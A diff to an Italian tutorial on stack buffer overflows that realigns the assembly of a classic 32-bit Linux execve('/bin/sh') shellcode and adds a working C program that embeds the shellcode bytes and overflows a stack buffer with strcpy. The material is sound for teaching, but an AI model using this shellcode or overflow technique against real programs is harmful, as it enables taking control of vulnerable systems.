@@ -377,23 +377,23 @@ Il problema della presenza degli 0 è risolvibile cercando di sostituire tutte l
   ```
 Il risultato, ricompilando come sopra, è:
 ```
-jmp 0x21 # 2 bytes
-popl %esi # 1 byte
-movl %esi,0x8(%esi) # 3 bytes
-xorl %eax,%eax # 2 bytes
-movb %eax,0x7(%esi) # 3 bytes
-movl %eax,0xc(%esi) # 3 bytes
-movb $0xb,%al # 2 bytes
-movl %esi,%ebx # 2 bytes
-leal 0x8(%esi),%ecx # 3 bytes
-leal 0xc(%esi),%edx # 3 bytes
-int $0x80 # 2 bytes
-xorl %ebx,%ebx # 2 bytes
-movl %ebx,%eax # 2 bytes
-inc %eax # 1 byte
-int $0x80 # 2 bytes
-call -0x20 # 5 bytes
-.string "/bin/sh" # 8 bytes
+jmp 0x21             # 2 bytes
+popl %esi            # 1 byte
+movl %esi,0x8(%esi)  # 3 bytes
+xorl %eax,%eax       # 2 bytes
+movb %eax,0x7(%esi)  # 3 bytes
+movl %eax,0xc(%esi)  # 3 bytes
+movb $0xb,%al        # 2 bytes
+movl %esi,%ebx       # 2 bytes
+leal 0x8(%esi),%ecx  # 3 bytes
+leal 0xc(%esi),%edx  # 3 bytes
+int $0x80            # 2 bytes
+xorl %ebx,%ebx       # 2 bytes
+movl %ebx,%eax       # 2 bytes
+inc %eax             # 1 byte
+int $0x80            # 2 bytes
+call -0x20           # 5 bytes
+.string "/bin/sh"    # 8 bytes
 ```
 ```
 0:    eb 1f            jmp 0x21                    \xeb\x1f
@@ -428,7 +428,31 @@ void main(){
 }
 ```
 
-> **Nota bene**: questo codice nelle versioni moderne di Linux NON FUNZIONA: shellcode viene allocato nella sezione .data che non è eseguibile. Si può verificare con gdb che almeno raggiunge l'inizio dello shellcode, ma poi l'esecuzione va in Segmentantion fault.
+> **Nota bene**: questo codice nelle versioni moderne di Linux **NON FUNZIONA**: shellcode viene allocato nella sezione .data, che non è eseguibile. Si può verificare con gdb che almeno raggiunge l'inizio dello shellcode, ma poi l'esecuzione va in Segmentantion fault. Invece la versione seguente, che alloca lo shellcode sullo stack (reso eseguibile da execstack) funziona:
+
+```
+#include<stdio.h>
+char shellcode[] =
+        "\xeb\x1f\x5e\x89\x76\x08\x31\xc0\x88\x46\x07\x89\x46\x0c\xb0\x0b"
+        "\x89\xf3\x8d\x4e\x08\x8d\x56\x0c\xcd\x80\x31\xdb\x89\xd8\x40\xcd"
+        "\x80\xe8\xdc\xff\xff\xff/bin/sh";
+
+char large_string[128];
+
+void main() {
+  char buffer[96];
+  int i;
+  long *long_ptr = (long *) large_string;
+
+  for (i = 0; i < 32; i++)
+    *(long_ptr + i) = (int) buffer;
+
+  for (i = 0; i < strlen(shellcode); i++)
+    large_string[i] = shellcode[i];
+
+  strcpy(buffer,large_string);
+}
+```
 
 ## Fase 3: exploit
 
